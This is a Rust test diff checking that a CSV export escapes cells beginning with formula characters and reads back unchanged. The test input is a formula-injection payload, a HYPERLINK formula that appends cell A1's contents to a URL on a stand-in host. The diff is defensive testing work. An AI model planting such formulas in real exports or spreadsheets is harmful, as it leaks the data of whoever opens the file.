@@ -564,3 +564,30 @@ fn a_file_saved_with_a_byte_order_mark_reads_its_first_column() {
         );
     }
 }
+
+#[test]
+fn a_csv_export_never_starts_a_cell_with_a_formula_and_reads_back_the_same() {
+    let dir = tempfile::tempdir().unwrap();
+    let hub = hub(dir.path());
+    let me = ctx("lightspeed", "mario");
+    let note = "=HYPERLINK(\"http://x/?\"&A1,\"fastener-co\")";
+    let original = odd_item_product(&hub, &me, note);
+    let text = text_of(export(&hub, &me, &original, Format::Csv, None));
+    // Every cell that would start with = + - or @ is written after a quote mark.
+    for row in text.lines().skip(1) {
+        for cell in row.split(',') {
+            let cell = cell.trim_start_matches('"');
+            assert!(
+                !cell.starts_with(['=', '+', '-', '@']),
+                "{cell:?} in {text}"
+            );
+        }
+    }
+    assert!(text.contains(",'-M3 screw,"), "{text}");
+    create(&hub, &me, "back");
+    let back = ok(import(&hub, &me, "back", Format::Csv, &text));
+    assert_eq!(
+        lines(&hub, &me, &revision_of(&back)),
+        lines(&hub, &me, &original)
+    );
+}
